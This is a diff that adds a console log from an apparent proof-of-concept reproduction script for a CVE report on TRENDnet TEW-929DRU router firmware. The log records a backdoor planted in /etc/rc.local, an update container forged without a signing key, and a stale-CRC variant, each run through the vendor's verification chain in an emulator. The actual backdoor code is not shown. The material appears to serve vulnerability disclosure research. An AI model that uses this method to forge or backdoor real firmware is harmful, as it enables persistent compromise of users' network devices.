@@ -1,0 +1,20 @@
+[1/6] unpack FIT / UBI / SquashFS
+UBI volumes (id: name): {0: 'kernel', 1: 'wifi_fw', 2: 'bt_fw', 3: 'ubi_rootfs', 4: 'rootfs_data'}
+  vol 0 kernel       LEBs=36   bytes=4571136   static reserved_pebs=50
+  vol 1 wifi_fw      LEBs=29   bytes=3682304   static reserved_pebs=50
+  vol 2 bt_fw        LEBs=1    bytes=126976    static reserved_pebs=3
+  vol 3 ubi_rootfs   LEBs=252  bytes=31997952  dynamic reserved_pebs=252
+[2/6] plant the backdoor in /etc/rc.local
+rc.local: 936 -> 1197 bytes
+[3/6] rebuild the SquashFS with stock mksquashfs (xz + ARM BCJ filter = what the vendor kernel supports)
+[4/6] forge the update container (no key needed) + the stale-CRC control
+ubi_rootfs: volume id 3, 252 LEBs x 126976 bytes; squashfs 31887360 bytes + 110592 padding bytes (0xff)
+wrote x/forge/TEW-929DRU_v1.0.0.15_POC.bin (47167222 bytes) header=b'UR_C01350165a4d89e'
+wrote x/forge/TEW-929DRU_v1.0.0.15_POC_stale_crc.bin (47167222 bytes) header=b'UR_C013501156995de'  <- forged payload, vendor CRC digits
+[5/6] build the qemu-aarch64 jail from the extracted rootfs
+fronted 562 ELF executables, 174 symlinks (busybox applets / ELF links)
+[6/6] run the vendor verification chain on the three images
+--- vendor_original: 32 transcript lines -> /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEW-929DRU__B10-30/_work/repro/logs/case_vendor_original.txt
+--- poc_backdoored: 32 transcript lines -> /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEW-929DRU__B10-30/_work/repro/logs/case_poc_backdoored.txt
+--- poc_stale_crc: 26 transcript lines -> /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEW-929DRU__B10-30/_work/repro/logs/case_poc_stale_crc.txt
+bash reproduce.sh "$R/_work/zip/TEW-929DRU_v1.0.0.15.bin" "$R/_work/repro"  78.30s user 3.99s system 126% cpu 1:04.86 total
